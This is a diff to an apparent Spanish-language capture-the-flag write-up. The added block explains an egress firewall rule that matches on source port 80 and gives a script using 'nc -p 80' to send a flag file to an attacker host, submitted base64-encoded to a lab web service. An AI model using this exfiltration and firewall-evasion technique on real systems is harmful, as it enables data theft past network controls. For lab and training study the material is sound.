@@ -68,6 +68,25 @@ EOF
 httpx -m POST -d user 'bob' -d script "$(base64 ex.sh)" http://10.168.192.7:80
 ```
 
+> Si con el listener ya arriba y la IP confirmada correcta esto sigue dando `ReadTimeout: timed
+> out`, es la consigna misma dando la pista: el admin no usó `--state RELATED,ESTABLISHED`, sino
+> que desbloqueó **todo el tráfico saliente por el puerto 80** — probablemente la regla matchea
+> por **puerto de origen** (para que el webserver pueda responderle a los clientes), no por
+> puerto de destino. Nuestra conexión `nc` sale con un puerto de origen al azar (destino 80), así
+> que el firewall la sigue bloqueando. Forzar que el `nc` de la VM también salga **desde el
+> puerto 80** con `-p 80` debería colarse por esa regla:
+>
+> ```bash
+> cat > ex.sh << 'EOF'
+> #!/bin/sh
+> KALI_IP="10.168.192.2"
+> KALI_PORT=80
+> nc -p 80 -w 3 "$KALI_IP" "$KALI_PORT" < /home/bob/bob_flag
+> EOF
+>
+> httpx -m POST -d user 'bob' -d script "$(base64 ex.sh)" http://10.168.192.7:80
+> ```
+
 ---
 
 ## 3. Forgotten (UDP)
